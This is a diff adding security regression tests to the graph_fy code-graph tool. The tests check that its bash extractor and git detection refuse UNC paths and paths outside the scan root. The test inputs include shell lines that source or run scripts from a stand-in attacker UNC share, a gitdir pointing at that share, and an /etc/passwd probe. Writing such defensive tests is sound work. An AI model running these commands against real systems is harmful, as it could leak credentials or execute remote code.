@@ -115,3 +115,168 @@ def test_step1_still_fails_loudly_on_a_nonexistent_path(tmp_path):
     marker = tmp_path / "graph_fy_out" / ".graphify_root"
     assert result.returncode != 0
     assert not marker.exists() or marker.read_text(encoding="utf-8") == ""
+
+
+def test_no_generated_skill_substitutes_input_path_into_python_code():
+    """#4762: Python blocks in generated skills must read the scan root from
+    graph_fy_out/.graphify_root rather than carrying a raw 'INPUT_PATH' literal.
+    """
+    skill_root = REPO_ROOT / "graph_fy"
+    bodies = sorted(skill_root.glob("skill*.md")) + sorted(skill_root.glob("skills/*/references/*.md"))
+    assert len(bodies) >= 4, f"expected generated skill bodies, found {len(bodies)}"
+    offenders = []
+    for body in bodies:
+        text = body.read_text(encoding="utf-8")
+        if "'INPUT_PATH'" in text:
+            offenders.append(str(body.relative_to(REPO_ROOT)))
+    assert not offenders, (
+        "a quoted 'INPUT_PATH' code literal survived in: " + ", ".join(offenders)
+    )
+
+
+# --- GHSA-g6c9-j4vm-mwq4: Out-of-root / UNC probe guards + #4602 ContextVar ---
+
+
+def _is_unc_str(s: str) -> bool:
+    return s[:2] in ("\\\\", "//")
+
+
+@pytest.mark.parametrize(
+    "spelling",
+    ["//attacker.example/share/x", "\\\\attacker.example\\share\\x"],
+)
+def test_safe_to_probe_refuses_unc(spelling):
+    from graph_fy import detect as detect_mod
+    from graph_fy.extractors import bash as bash_mod
+
+    root = Path("/corpus").resolve()
+    assert bash_mod._safe_to_probe(Path(spelling), root) is False
+    assert bash_mod._safe_to_probe(Path(spelling), None) is False
+    assert detect_mod._is_unc_path(Path(spelling)) is True
+
+
+def test_safe_to_probe_bounds_and_resolve_safe(tmp_path):
+    from graph_fy import detect as detect_mod
+    from graph_fy.extractors import bash as bash_mod
+
+    root = tmp_path.resolve()
+    target = root / "lib.sh"
+    target.write_text("echo hi\n", encoding="utf-8")
+
+    assert bash_mod._safe_to_probe(Path("/etc/passwd"), root) is False
+    assert bash_mod._safe_to_probe(target, root) is True
+    assert bash_mod._safe_to_probe(Path("lib.sh"), None) is True
+    assert bash_mod._resolve_safe(Path("//attacker.example/share/x.sh"), root) is None
+    assert bash_mod._resolve_safe(target, root) == target.resolve()
+    assert detect_mod._is_unc_path(Path("/home/user/.git/worktrees/x")) is False
+
+
+@pytest.fixture
+def armed_unc_probes(monkeypatch):
+    import pathlib
+    hits: list[tuple[str, str]] = []
+    for name in ("exists", "is_file", "is_dir"):
+        original = getattr(pathlib.Path, name)
+
+        def make(orig, probe_name):
+            def wrapper(self, *args, **kwargs):
+                if _is_unc_str(str(self)):
+                    hits.append((probe_name, str(self)))
+                return orig(self, *args, **kwargs)
+            return wrapper
+
+        monkeypatch.setattr(pathlib.Path, name, make(original, name))
+    return hits
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        pytest.param("source //attacker.example/share/x.sh", id="source-prefixed"),
+        pytest.param(". //attacker.example/share/x.sh", id="dot-command"),
+        pytest.param("python3 //attacker.example/share/x.py", id="interpreter-invocation"),
+    ],
+)
+def test_bash_unc_source_is_never_probed(line, armed_unc_probes, tmp_path):
+    from graph_fy.extractors import bash as bash_mod
+    from graph_fy.extractors.base import set_active_scan_root
+
+    prev = set_active_scan_root(tmp_path.resolve())
+    try:
+        script = tmp_path / "build.sh"
+        script.write_text(f"#!/bin/bash\n{line}\n", encoding="utf-8")
+        result = bash_mod.extract_bash(script)
+    finally:
+        set_active_scan_root(prev)
+
+    assert armed_unc_probes == [], f"UNC path was stat-ed: {armed_unc_probes}"
+    unc_edges = [
+        e for e in result.get("edges", [])
+        if _is_unc_str(str(e.get("target_file", "") or ""))
+        or _is_unc_str(str(e.get("target", "") or ""))
+    ]
+    assert unc_edges == [], "an edge to the UNC target was emitted"
+
+
+def test_bash_legitimate_in_tree_source_still_resolves(armed_unc_probes, tmp_path):
+    from graph_fy.extractors import bash as bash_mod
+    from graph_fy.extractors.base import set_active_scan_root
+
+    prev = set_active_scan_root(tmp_path.resolve())
+    try:
+        (tmp_path / "lib.sh").write_text("echo lib\n", encoding="utf-8")
+        script = tmp_path / "build.sh"
+        script.write_text("#!/bin/bash\nsource ./lib.sh\n", encoding="utf-8")
+        result = bash_mod.extract_bash(script)
+    finally:
+        set_active_scan_root(prev)
+
+    assert armed_unc_probes == []
+    resolved_edges = [
+        e for e in result.get("edges", []) if "lib.sh" in str(e.get("target_file", ""))
+    ]
+    assert resolved_edges, "legitimate in-tree `source ./lib.sh` was dropped"
+
+
+@pytest.mark.parametrize(
+    "gitdir",
+    ["//attacker.example/share", "\\\\attacker.example\\share"],
+)
+def test_detect_refuses_unc_gitdir(gitdir, armed_unc_probes, tmp_path):
+    from graph_fy import detect as detect_mod
+
+    (tmp_path / ".git").write_text(f"gitdir: {gitdir}\n", encoding="utf-8")
+    assert detect_mod._git_info_exclude(tmp_path) is None
+    assert detect_mod._linked_worktree_main_root(tmp_path) is None
+    assert armed_unc_probes == [], f"UNC gitdir was stat-ed: {armed_unc_probes}"
+
+
+def test_scan_root_contextvar_thread_isolation():
+    """#4602: Concurrent threads setting active_scan_root must be isolated via ContextVar."""
+    import threading
+    from graph_fy.extractors import base as base_mod
+
+    barrier = threading.Barrier(2)
+    seen = {}
+
+    def worker(name: str, root_value: Path) -> None:
+        previous = base_mod.set_active_scan_root(root_value)
+        barrier.wait()
+        seen[name] = (base_mod.active_scan_root(), previous)
+        base_mod.set_active_scan_root(previous)
+        barrier.wait()
+        seen[name + ":after"] = base_mod.active_scan_root()
+
+    r_a, r_b = Path("/root-a"), Path("/root-b")
+    t1 = threading.Thread(target=worker, args=("A", r_a))
+    t2 = threading.Thread(target=worker, args=("B", r_b))
+    t1.start()
+    t2.start()
+    t1.join()
+    t2.join()
+
+    assert seen["A"] == (r_a, None)
+    assert seen["B"] == (r_b, None)
+    assert seen["A:after"] is None
+    assert seen["B:after"] is None
+
